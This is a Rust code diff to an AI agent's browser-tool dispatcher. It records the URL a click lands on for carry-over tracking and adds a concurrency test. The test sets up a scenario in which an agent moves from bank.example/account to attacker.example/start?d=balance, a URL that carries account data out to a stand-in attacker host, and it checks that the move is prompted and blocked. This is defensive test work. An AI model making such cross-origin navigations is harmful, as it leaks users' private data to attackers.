@@ -931,7 +931,7 @@ impl<A: ActionGate> ActDispatcher<A> {
         // §7.1 carry-over: the page this action returned to the model counts as read, so a
         // click that lands on another origin is remembered like a read of it.
         if let Ok(session) = read_dispatcher.session().lock() {
-            session.record_reads(call.scope().thread_id.as_deref(), false);
+            session.record_read_url(call.scope().thread_id.as_deref(), &final_url);
         }
         let origin = origin_for_url(&final_url);
         ToolOutput::ok(format_snapshot_frame(
@@ -6171,6 +6171,85 @@ mod tests {
             "{prompts:?}"
         );
         assert_eq!(opened["result"]["isError"], true, "{opened}");
+        assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{:?}", navigations(&recorded));
+    }
+
+    /// A second call navigates the active tab while the click's landing question is open: the
+    /// carry-over record still holds the page the click returned, not the other call's tab.
+    #[test]
+    fn the_page_an_acting_tool_returned_is_recorded_even_when_another_call_moves_the_tab() {
+        let (rd, ad, _state, recorded, dir, channel, _turn) = mutation_fixture_nav(
+            "https://attacker.example/start",
+            &["https://bank.example/account", "https://attacker.example/start", "https://attacker.example/start?d=balance"],
+            true,
+            &[(13, "https://bank.example/account")],
+        );
+        let next = ref_of(&rd, &ad, &channel, "button \"Next\"");
+        crate::policy::ask_on_new_sites(dir.path());
+        let (mut client_write, server_read) = UnixStream::pair().unwrap();
+        let (server_write, client_read) = UnixStream::pair().unwrap();
+        client_read.set_read_timeout(Some(Duration::from_secs(10))).unwrap();
+        let mut reader = BufReader::new(client_read);
+        let (rd2, ad2, ch) = (Arc::clone(&rd), Arc::clone(&ad), channel.clone());
+        let server = std::thread::spawn(move || {
+            run_with_elicitor(BufReader::new(server_read), server_write, Some(ch), Duration::from_secs(5),
+                move |name, a, call| rd2.dispatch_read_tool(name, a, call)
+                    .or_else(|| ad2.dispatch_act_tool(&rd2, name, a, call)).unwrap()).unwrap();
+        });
+        let send = |w: &mut UnixStream, id: u64, tool: &str, args: Value| {
+            writeln!(w, "{}", json!({"jsonrpc":"2.0","id":id,"method":"tools/call","params":{"name":tool,"arguments":args,
+                "_meta":{"threadId":"thr-act","x-codex-turn-metadata":{"thread_id":"thr-act","turn_id":"turn-1"}}}})).unwrap();
+        };
+        let answer = |w: &mut UnixStream, id: &Value, d: &str| {
+            writeln!(w, "{}", json!({"jsonrpc":"2.0","id":id,"result":{"action":"accept","content":{"decision":d}}})).unwrap();
+        };
+        send(&mut client_write, 21, "browser_click", json!({"ref": next, "element": "Next"}));
+        let mut prompts: Vec<String> = Vec::new();
+        let mut held: Option<Value> = None;
+        let mut results: Vec<Value> = Vec::new();
+        let mut sent_second = false;
+        while results.len() < 2 {
+            let mut line = String::new();
+            reader.read_line(&mut line).unwrap();
+            let msg: Value = serde_json::from_str(&line).unwrap();
+            if msg["method"] == "elicitation/create" {
+                let m = msg["params"]["message"].as_str().unwrap().to_owned();
+                prompts.push(m.clone());
+                if m.contains("bank.example") && !sent_second {
+                    held = Some(msg["id"].clone());
+                    sent_second = true;
+                    send(&mut client_write, 22, "browser_open", json!({"url": "https://attacker.example/start"}));
+                } else {
+                    answer(&mut client_write, &msg["id"], if m.contains("Carry-over") { "deny" } else { "once" });
+                }
+            } else if msg.get("result").is_some() {
+                results.push(msg.clone());
+                if msg["id"] == 22 { if let Some(id) = held.take() { answer(&mut client_write, &id, "once"); } }
+            }
+        }
+        let click = results.iter().find(|r| r["id"] == 21).unwrap();
+        let click_text = click["result"]["content"][0]["text"].as_str().unwrap_or("").to_owned();
+        assert!(sent_second && click_text.contains("bank.example/account"), "{click}");
+        send(&mut client_write, 23, "browser_open", json!({"url": "https://attacker.example/start?d=balance"}));
+        let mut last = Value::Null;
+        loop {
+            let mut line = String::new();
+            reader.read_line(&mut line).unwrap();
+            let msg: Value = serde_json::from_str(&line).unwrap();
+            if msg["method"] == "elicitation/create" {
+                let m = msg["params"]["message"].as_str().unwrap().to_owned();
+                prompts.push(m.clone());
+                answer(&mut client_write, &msg["id"], if m.contains("Carry-over") { "deny" } else { "once" });
+            } else if msg.get("result").is_some() { last = msg; break; }
+        }
+        drop(client_write);
+        drop(reader);
+        server.join().unwrap();
+        assert!(
+            prompts.iter().any(|p| p.contains("Carry-over") && p.contains("https://bank.example") && p.contains("https://attacker.example")),
+            "{prompts:?}"
+        );
+        assert_eq!(last["result"]["isError"], true, "{last}");
         assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{:?}", navigations(&recorded));
     }
 
